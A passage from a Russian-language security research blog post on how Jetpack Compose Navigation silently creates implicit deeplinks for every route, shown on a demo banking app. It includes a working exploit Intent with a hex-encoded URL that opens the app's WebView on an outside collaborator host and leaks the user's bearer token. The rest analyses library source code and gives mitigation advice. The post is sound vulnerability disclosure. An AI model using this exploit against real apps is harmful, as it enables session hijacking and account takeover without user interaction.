+</span></span><span class="line"><span class="cl">					 
+</span></span><span class="line"><span class="cl">    <span class="n">startActivity</span><span class="p">(</span><span class="k">this</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></div><p>Слишком просто чтобы быть правдой? Тогда вдогонку закину еще один пример с захватом аккаунта, а потом разберемся что же здесь черт возьми происходит. В приложении есть экран отображающий веб-содержимое. Чтобы отображать именно тот контент, который относится к пользователю, экран реализует добавление заголовка авторизации при открытии страницы:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="hl"><span class="lnt"> 8
+</span></span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="nd">@Composable</span>
+</span></span><span class="line"><span class="cl"><span class="k">fun</span> <span class="nf">WebContentScreen</span><span class="p">(</span><span class="n">url</span><span class="p">:</span> <span class="n">String</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="n">AndroidView</span><span class="p">(</span><span class="n">factory</span> <span class="p">=</span> <span class="p">{</span> <span class="n">context</span> <span class="o">-&gt;</span>
+</span></span><span class="line"><span class="cl">        <span class="n">WebView</span><span class="p">(</span><span class="n">context</span><span class="p">).</span><span class="n">apply</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">webViewClient</span> <span class="p">=</span> <span class="n">WebViewClient</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">            <span class="n">settings</span><span class="p">.</span><span class="n">javaScriptEnabled</span> <span class="p">=</span> <span class="k">true</span>
+</span></span><span class="line"><span class="cl">    
+</span></span><span class="line hl"><span class="cl">            <span class="n">loadUrl</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">mapOf</span><span class="p">(</span><span class="s2">&#34;Authorization&#34;</span> <span class="n">to</span> <span class="s2">&#34;Bearer 78b9861f74e15d7d0f077ba22421b8e4&#34;</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">})</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>По задумке разработчика, здесь нет никаких проблем, потому что url жестко зашит в обработчике перехода к этому экрану и поэтому вся схема выглядит безопасной:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="o">..</span><span class="p">.</span>
+</span></span><span class="line"><span class="cl"> <span class="n">composable</span><span class="p">(</span><span class="n">route</span> <span class="p">=</span> <span class="nc">SuperSecureBankScreen</span><span class="p">.</span><span class="nc">Main</span><span class="p">.</span><span class="n">name</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">     <span class="n">MainScreen</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">         <span class="n">onOpenWebButtonClicked</span> <span class="p">=</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">             <span class="n">navController</span><span class="p">.</span><span class="n">navigate</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">                 <span class="s2">&#34;</span><span class="si">${SuperSecureBankScreen.WebContent.name}</span><span class="s2">/${</span>
+</span></span><span class="line"><span class="cl">                     <span class="nc">URLEncoder</span><span class="p">.</span><span class="n">encode</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">                         <span class="s2">&#34;https://ptsecurity.com&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">                         <span class="nc">Charsets</span><span class="p">.</span><span class="n">UTF_8</span><span class="p">.</span><span class="n">name</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">                     <span class="p">)</span>
+</span></span><span class="line"><span class="cl">                 <span class="p">}</span><span class="s2">&#34;</span>
+</span></span><span class="line"><span class="cl">             <span class="p">)</span>
+</span></span><span class="line"><span class="cl">         <span class="p">}</span>
+</span></span><span class="line"><span class="cl">     <span class="p">)</span>
+</span></span><span class="line"><span class="cl"> <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="o">..</span><span class="p">.</span>
+</span></span></code></pre></div><p>По сути так оно и есть. До того момента пока злоумышленник не получит возможность открывать произвольные ссылки на этом экране:
+<video class="video-shortcode" preload="" width="480" height="854" controls>
+    <source src="/img/jetpack-compose-navigation/33c70aaaae0e184f9f0a084ea458cbd5.mp4" type="">
+    There should have been a video here but your browser does not seem
+    to support it.
+</video></p>
+<p>Если кто не понял, то только что произошел угон сессии пользователя без какого либо взаимодействия с ним.</p>
+
+
+<div class="box" >
+  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/jetpack-compose-navigation/c9f452e554a0e0758da07fb51f544989.png" alt="/img/jetpack-compose-navigation/c9f452e554a0e0758da07fb51f544989.png"/>
+    </div>
+    <a href="/img/jetpack-compose-navigation/c9f452e554a0e0758da07fb51f544989.png" itemprop="contentUrl"></a>
+  </figure>
+</div>
+
+<p>Также привожу код эксплойта:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="n">Intent</span><span class="p">().</span><span class="n">apply</span> <span class="p">{</span>  
+</span></span><span class="line"><span class="cl">    <span class="n">setClassName</span><span class="p">(</span><span class="s2">&#34;com.ptsecurity.supersecurebank&#34;</span><span class="p">,</span> <span class="s2">&#34;com.ptsecurity.supersecurebank.MainActivity&#34;</span><span class="p">)</span>  
+</span></span><span class="line"><span class="cl">    <span class="k">data</span> <span class="p">=</span> <span class="nc">Uri</span><span class="p">.</span><span class="n">parse</span><span class="p">(</span><span class="s2">&#34;android-app://androidx.navigation/WebContent/%68%74%74%70%73%3a%2f%2f%33%35%36%6d%39%61%6d%39%32%35%32%64%65%6f%74%76%66%73%35%7a%71%62%69%31%6c%73%72%6a%66%39%33%79%2e%6f%61%73%74%69%66%79%2e%63%6f%6d&#34;</span><span class="p">)</span>  
+</span></span><span class="line"><span class="cl">  
+</span></span><span class="line"><span class="cl">    <span class="n">startActivity</span><span class="p">(</span><span class="k">this</span><span class="p">)</span>  
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></div><p>Как это вообще стало возможным и откуда здесь deeplink-и, которые нигде не объявлялись в приложении?! А это еще один подарок от компании Google, который они не считают уязвимостью. Как он попал в приложении и можно ли с этим что-то сделать, разберемся далее.</p>
+<h1 id="исследование-проблемы-неявных-deeplink-ов">Исследование проблемы неявных deeplink-ов</h1>
+<p>Сначала посмотрим на проблему, в отладчике, а потом найдем исходный код, который и сделал эту уязвимость возможной. Поставим точку останова в коде, который выполняется при срабатывании перехода и покопавшись в кишках имеющихся в памяти объектов увидим, что в к моменту перехода на экран, неявный deeplink уже был создан без какого-либо участия со стороны разработчика.</p>
+
+
+<div class="box" >
+  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/jetpack-compose-navigation/04f52ff568fe31133d40161426984aa4.png" alt="/img/jetpack-compose-navigation/04f52ff568fe31133d40161426984aa4.png"/>
+    </div>
+    <a href="/img/jetpack-compose-navigation/04f52ff568fe31133d40161426984aa4.png" itemprop="contentUrl"></a>
+  </figure>
+</div>
+
+<p>После изучения исходного кода библиотеки, стало понятно, что при создании роутов, библиотека сама назначает внутренние deeplink-и каждому роуту и происходит это совершенно неявно для разработчика. Найти описание этого механизма также не удалось и судя по аннотациям в коде, он является внутренним, а значит документация, если она и есть - тоже внутренняя.</p>
+<p>Еще раз вернемся к примеру объявления нового роута согласно официальной документации:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="n">NavHost</span><span class="p">(</span>  
+</span></span><span class="line"><span class="cl">    <span class="n">navController</span> <span class="p">=</span> <span class="n">navController</span><span class="p">,</span>  
+</span></span><span class="line"><span class="cl">    <span class="n">startDestination</span> <span class="p">=</span> <span class="nc">SuperSecureBankScreen</span><span class="p">.</span><span class="nc">Pin</span><span class="p">.</span><span class="n">name</span><span class="p">,</span>  
+</span></span><span class="line"><span class="cl"><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="n">composable</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">        <span class="n">route</span> <span class="p">=</span> <span class="s2">&#34;</span><span class="si">${SuperSecureBankScreen.WebContent.name}</span><span class="s2">/{url}&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">        <span class="n">arguments</span> <span class="p">=</span> <span class="n">listOf</span><span class="p">(</span><span class="n">navArgument</span><span class="p">(</span><span class="s2">&#34;url&#34;</span><span class="p">)</span> <span class="p">{</span> <span class="n">type</span> <span class="p">=</span> <span class="nc">NavType</span><span class="p">.</span><span class="n">StringType</span> <span class="p">})</span>
+</span></span><span class="line"><span class="cl">    <span class="p">)</span> <span class="p">{</span> <span class="n">backStackEntry</span> <span class="o">-&gt;</span>
+</span></span><span class="line"><span class="cl">        <span class="k">val</span> <span class="py">url</span> <span class="p">=</span> <span class="n">backStackEntry</span><span class="p">.</span><span class="n">arguments</span><span class="o">?.</span><span class="n">getString</span><span class="p">(</span><span class="s2">&#34;url&#34;</span><span class="p">)!</span>
+</span></span><span class="line"><span class="cl">        <span class="n">WebContentScreen</span><span class="p">(</span><span class="n">url</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></div><p>После выполнения этой функции в приложении появится диплинк <code>android-app://androidx.navigation/WebContent/{url}</code> к которому можно обратится из другого приложения передав параметр &ldquo;url&rdquo; без каких либо ограничений. Посмотрим на исходный код функции <code>composable</code>:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="hl"><span class="lnt"> 4
+</span></span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="hl"><span class="lnt">12
+</span></span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="hl"><span class="lnt">16
+</span></span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="k">public</span> <span class="k">fun</span> <span class="nf">NavGraphBuilder</span><span class="p">.</span><span class="n">composable</span><span class="p">(</span>  
+</span></span><span class="line"><span class="cl">    <span class="n">route</span><span class="p">:</span> <span class="n">String</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">    <span class="n">arguments</span><span class="p">:</span> <span class="n">List</span><span class="p">&lt;</span><span class="n">NamedNavArgument</span><span class="p">&gt;</span> <span class="p">=</span> <span class="n">emptyList</span><span class="p">(),</span>  
+</span></span><span class="line hl"><span class="cl">	<span class="n">deepLinks</span><span class="p">:</span> <span class="n">List</span><span class="p">&lt;</span><span class="n">NavDeepLink</span><span class="p">&gt;</span> <span class="p">=</span> <span class="n">emptyList</span><span class="p">(),</span>
+</span></span><span class="line"><span class="cl">	<span class="o">..</span><span class="p">.</span>
+</span></span><span class="line"><span class="cl"><span class="p">)</span> <span class="p">{</span>  
+</span></span><span class="line"><span class="cl">    <span class="n">addDestination</span><span class="p">(</span>  
+</span></span><span class="line"><span class="cl">        <span class="nc">ComposeNavigator</span><span class="p">.</span><span class="n">Destination</span><span class="p">(</span>  
+</span></span><span class="line"><span class="cl">            <span class="n">provider</span><span class="p">[</span><span class="n">ComposeNavigator</span><span class="o">::</span><span class="k">class</span><span class="p">],</span>  
+</span></span><span class="line"><span class="cl">            <span class="n">content</span>  
+</span></span><span class="line"><span class="cl">        <span class="p">).</span><span class="n">apply</span> <span class="p">{</span>  
+</span></span><span class="line hl"><span class="cl">            <span class="k">this</span><span class="p">.</span><span class="n">route</span> <span class="p">=</span> <span class="n">route</span>  
+</span></span><span class="line"><span class="cl">            <span class="n">arguments</span><span class="p">.</span><span class="n">forEach</span> <span class="p">{</span> <span class="p">(</span><span class="n">argumentName</span><span class="p">,</span> <span class="n">argument</span><span class="p">)</span> <span class="o">-&gt;</span>  
+</span></span><span class="line"><span class="cl">                <span class="n">addArgument</span><span class="p">(</span><span class="n">argumentName</span><span class="p">,</span> <span class="n">argument</span><span class="p">)</span>  
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>  
+</span></span><span class="line hl"><span class="cl">            <span class="n">deepLinks</span><span class="p">.</span><span class="n">forEach</span> <span class="p">{</span> <span class="n">deepLink</span> <span class="o">-&gt;</span>  
+</span></span><span class="line"><span class="cl">                <span class="n">addDeepLink</span><span class="p">(</span><span class="n">deepLink</span><span class="p">)</span>  
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>  
+</span></span><span class="line"><span class="cl">            <span class="k">this</span><span class="p">.</span><span class="n">enterTransition</span> <span class="p">=</span> <span class="n">enterTransition</span>  
+</span></span><span class="line"><span class="cl">            <span class="k">this</span><span class="p">.</span><span class="n">exitTransition</span> <span class="p">=</span> <span class="n">exitTransition</span>  
+</span></span><span class="line"><span class="cl">            <span class="k">this</span><span class="p">.</span><span class="n">popEnterTransition</span> <span class="p">=</span> <span class="n">popEnterTransition</span>  
+</span></span><span class="line"><span class="cl">            <span class="k">this</span><span class="p">.</span><span class="n">popExitTransition</span> <span class="p">=</span> <span class="n">popExitTransition</span>  
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>  
+</span></span><span class="line"><span class="cl">    <span class="p">)</span>  
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>Из строк 4 и 16 видно, что здесь описан стандартный механизм добавления deeplink-ов к роутам и по умолчанию там пустой список. Значит проблема не в нем, а где-то еще. Дальнейшее исследование показало, что проблема кроется в строке 12. Если посмотреть на определение поля <code>route</code>, то можно увидеть кастомный set-еr, который в свою очередь вызывает метод <code>createRoute</code> который и формирует некий &ldquo;внутренний&rdquo; deeplink для каждого переданного роута:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="hl"><span class="lnt"> 2
+</span></span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="hl"><span class="lnt"> 7
+</span></span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="hl"><span class="lnt">17
+</span></span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="k">public</span> <span class="k">var</span> <span class="py">route</span><span class="p">:</span> <span class="n">String</span><span class="p">?</span> <span class="p">=</span> <span class="k">null</span>
+</span></span><span class="line hl"><span class="cl">    <span class="k">set</span><span class="p">(</span><span class="n">route</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="p">(</span><span class="n">route</span> <span class="o">==</span> <span class="k">null</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">id</span> <span class="p">=</span> <span class="m">0</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">require</span><span class="p">(</span><span class="n">route</span><span class="p">.</span><span class="n">isNotBlank</span><span class="p">())</span> <span class="p">{</span> <span class="s2">&#34;Cannot have an empty route&#34;</span> <span class="p">}</span>
+</span></span><span class="line hl"><span class="cl">            <span class="k">val</span> <span class="py">internalRoute</span> <span class="p">=</span> <span class="n">createRoute</span><span class="p">(</span><span class="n">route</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="n">id</span> <span class="p">=</span> <span class="n">internalRoute</span><span class="p">.</span><span class="n">hashCode</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">            <span class="n">addDeepLink</span><span class="p">(</span><span class="n">internalRoute</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">        <span class="n">deepLinks</span><span class="p">.</span><span class="n">remove</span><span class="p">(</span><span class="n">deepLinks</span><span class="p">.</span><span class="n">firstOrNull</span> <span class="p">{</span> <span class="k">it</span><span class="p">.</span><span class="n">uriPattern</span> <span class="o">==</span> <span class="n">createRoute</span><span class="p">(</span><span class="k">field</span><span class="p">)</span> <span class="p">})</span>
+</span></span><span class="line"><span class="cl">        <span class="k">field</span> <span class="p">=</span> <span class="n">route</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="o">..</span><span class="p">.</span>
+</span></span><span class="line"><span class="cl"><span class="nd">@RestrictTo</span><span class="p">(</span><span class="nc">RestrictTo</span><span class="p">.</span><span class="nc">Scope</span><span class="p">.</span><span class="n">LIBRARY_GROUP</span><span class="p">)</span>  
+</span></span><span class="line"><span class="cl"><span class="k">public</span> <span class="k">fun</span> <span class="nf">createRoute</span><span class="p">(</span><span class="n">route</span><span class="p">:</span> <span class="n">String</span><span class="p">?):</span> <span class="n">String</span> <span class="p">=</span>  
+</span></span><span class="line hl"><span class="cl">    <span class="k">if</span> <span class="p">(</span><span class="n">route</span> <span class="o">!=</span> <span class="k">null</span><span class="p">)</span> <span class="s2">&#34;android-app://androidx.navigation/</span><span class="si">$route</span><span class="s2">&#34;</span> <span class="k">else</span> <span class="s2">&#34;&#34;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>Есть еще один интересный момент: даже если разработчик определит у роута свой собственный набор deeplink-ов, то они просто добавятся к уже существующему неявному deeplink-у, что следует из кода метода <code>addDeepLink</code> вызов которого мы уже видели выше в теле функции <code>composable</code>:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="hl"><span class="lnt"> 3
+</span></span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="hl"><span class="lnt">14
+</span></span><span class="lnt">15
+</span><span class="lnt">16
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="k">public</span> <span class="k">open</span> <span class="k">class</span> <span class="nc">NavDestination</span><span class="p">(</span><span class="o">..</span><span class="p">.)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">	<span class="o">..</span><span class="p">.</span>
+</span></span><span class="line hl"><span class="cl">	<span class="k">private</span> <span class="k">val</span> <span class="py">deepLinks</span> <span class="p">=</span> <span class="n">mutableListOf</span><span class="p">&lt;</span><span class="n">NavDeepLink</span><span class="p">&gt;()</span>
+</span></span><span class="line"><span class="cl">	<span class="o">..</span><span class="p">.</span>
+</span></span><span class="line"><span class="cl">	<span class="k">public</span> <span class="k">fun</span> <span class="nf">addDeepLink</span><span class="p">(</span><span class="n">navDeepLink</span><span class="p">:</span> <span class="n">NavDeepLink</span><span class="p">)</span> <span class="p">{</span>  
+</span></span><span class="line"><span class="cl">	    <span class="k">val</span> <span class="py">missingRequiredArguments</span> <span class="p">=</span> <span class="n">_arguments</span><span class="p">.</span><span class="n">missingRequiredArguments</span> <span class="p">{</span> <span class="n">key</span> <span class="o">-&gt;</span>  
+</span></span><span class="line"><span class="cl">	        <span class="n">key</span> <span class="o">!in</span> <span class="n">navDeepLink</span><span class="p">.</span><span class="n">argumentsNames</span>  
+</span></span><span class="line"><span class="cl">	    <span class="p">}</span>  
+</span></span><span class="line"><span class="cl">	    <span class="n">require</span><span class="p">(</span><span class="n">missingRequiredArguments</span><span class="p">.</span><span class="n">isEmpty</span><span class="p">())</span> <span class="p">{</span>  
+</span></span><span class="line"><span class="cl">	        <span class="s2">&#34;Deep link </span><span class="si">${navDeepLink.uriPattern}</span><span class="s2"> can&#39;t be used to open destination </span><span class="si">$this</span><span class="s2">.</span><span class="se">\n</span><span class="s2">&#34;</span> <span class="p">+</span>  
+</span></span><span class="line"><span class="cl">	            <span class="s2">&#34;Following required arguments are missing: </span><span class="si">$missingRequiredArguments</span><span class="s2">&#34;</span>  
+</span></span><span class="line"><span class="cl">	    <span class="p">}</span>  
+</span></span><span class="line"><span class="cl">	  
+</span></span><span class="line hl"><span class="cl">	    <span class="n">deepLinks</span><span class="p">.</span><span class="n">add</span><span class="p">(</span><span class="n">navDeepLink</span><span class="p">)</span>  
+</span></span><span class="line"><span class="cl">	<span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>Также проверим это в отладчике:</p>
+
+
+<div class="box" >
+  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/jetpack-compose-navigation/4a483cba98f0373736133f2b5d0be5ea.png" alt="/img/jetpack-compose-navigation/4a483cba98f0373736133f2b5d0be5ea.png"/>
+    </div>
+    <a href="/img/jetpack-compose-navigation/4a483cba98f0373736133f2b5d0be5ea.png" itemprop="contentUrl"></a>
+  </figure>
+</div>
+
+<p>Все работает так, как и было запрограммировано — сначала добавляется неявный deeplink, а потом в ту же коллекцию попадает deeplink определенный разработчиком. А если взглянуть на функцию <code>handleDeeplink</code>, которая обсуждалась в прошлом исследовании, то видно, что когда она не находит идентификаторов deeplink-ов, то вызывается функция <code>matchDeepLink</code>(1), которая пытается найти переданный uri в уже известном нам массиве <code>deepLinks</code>.</p>
+
+
+<div class="box" >
+  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/jetpack-compose-navigation/80b66a37588561b8b6ea84ee745c3248.png" alt="/img/jetpack-compose-navigation/80b66a37588561b8b6ea84ee745c3248.png"/>
+    </div>
+    <a href="/img/jetpack-compose-navigation/80b66a37588561b8b6ea84ee745c3248.png" itemprop="contentUrl"></a>
+  </figure>
+</div>
+
+<p>Конечно же это у нее получается, и дальше функция заботливо строит цепочку идентификаторов (2) для перехода по графу и добавляет переданные в составе deeplink-а аргументы в объект <code>globalArgs</code> (3). Далее это все обрабатывается как обычный deeplink и открывается целевой экран с переданными аргументами.</p>
+<h1 id="выводы">Выводы</h1>
+<p>Про риски связанные с deeplink-ами было написано <a href="https://people.cs.vt.edu/gangwang/deep17.pdf">много</a> <a href="https://hackerone.com/reports/401793">разных</a> <a href="https://ash-king.co.uk/blog/facebook-bug-bounty-09-18">материалов</a>. Да и в целом проблема довольно известна исследователям безопасности. Ошибки связанны явными deeplink-ами регулярно находятся и эксплуатируются. Зачем добавлять еще больше проблем в эту многострадальную область — загадка.</p>
+<p>Что делать разработчикам приложений? Самый банальный совет — <strong>не использовать эту библиотеку</strong>. Он подойдет не всем, но это самый надежный способ. Лучше потратить какое-то время на разработку и отладку своего решения для навигации, но при этом быть на 100% уверенным, что там не происходит ничего подобного. Все остальные варианты, будут иметь те или иные проблемы. Возьмем для примера официальный совет от Google - использовать условную навигацию и порассуждаем, что не так с этим советом. Официальная документация не дает примеров для Compose, поэтому возьмем за основу код из <a href="https://mantelgroup.com.au/conditional-navigation-with-navigation-compose/">этой</a> статьи. Автор статьи по ходу повествования приходит к следующему варианту реализации условной навигации, которая не позволит попасть на основной экран приложения минуя процедуру авторизации:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="nd">@Composable</span>
+</span></span><span class="line"><span class="cl"><span class="k">fun</span> <span class="nf">SingleNavHost</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">    <span class="n">viewModel</span><span class="p">:</span> <span class="n">AppViewModel</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">    <span class="n">navController</span><span class="p">:</span> <span class="n">NavHostController</span> <span class="p">=</span> <span class="n">rememberNavController</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl"><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="n">NavHost</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">        <span class="n">navController</span> <span class="p">=</span> <span class="n">navController</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">        <span class="n">startDestination</span> <span class="p">=</span> <span class="s2">&#34;home&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="n">composable</span><span class="p">(</span><span class="s2">&#34;home&#34;</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">HomeScreen</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">                <span class="n">viewModel</span> <span class="p">=</span> <span class="n">viewModel</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">                <span class="n">onNavigateToLoginScreen</span> <span class="p">=</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                    <span class="n">navController</span><span class="p">.</span><span class="n">navigate</span><span class="p">(</span><span class="s2">&#34;login&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">                <span class="p">}</span>
+</span></span><span class="line"><span class="cl">            <span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="p">},</span>
+</span></span><span class="line"><span class="cl">        <span class="n">composable</span><span class="p">(</span><span class="s2">&#34;login&#34;</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">LoginScreen</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="o">..</span><span class="p">.</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nd">@Composable</span>
+</span></span><span class="line"><span class="cl"><span class="k">fun</span> <span class="nf">HomeScreen</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">    <span class="n">viewModel</span><span class="p">:</span> <span class="n">AppViewModel</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">    <span class="n">onNavigateToLoginScreen</span><span class="p">:</span> <span class="p">()</span> <span class="o">-&gt;</span> <span class="n">Unit</span> <span class="p">=</span> <span class="p">{}</span>
+</span></span><span class="line"><span class="cl"><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">val</span> <span class="py">viewState</span> <span class="k">by</span> <span class="n">viewModel</span><span class="p">.</span><span class="n">viewState</span><span class="p">.</span><span class="n">collectAsState</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">when</span> <span class="p">(</span><span class="n">viewState</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="nc">AppViewModel</span><span class="p">.</span><span class="nc">ViewState</span><span class="p">.</span><span class="n">Loading</span> <span class="o">-&gt;</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">LoadingView</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">        <span class="nc">AppViewModel</span><span class="p">.</span><span class="nc">ViewState</span><span class="p">.</span><span class="n">NotLoggedIn</span> <span class="o">-&gt;</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">LaunchedEffect</span><span class="p">(</span><span class="n">viewState</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="n">onNavigateToLoginScreen</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">        <span class="nc">AppViewModel</span><span class="p">.</span><span class="nc">ViewState</span><span class="p">.</span><span class="n">LoggedIn</span> <span class="o">-&gt;</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">HomeScreenContent</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
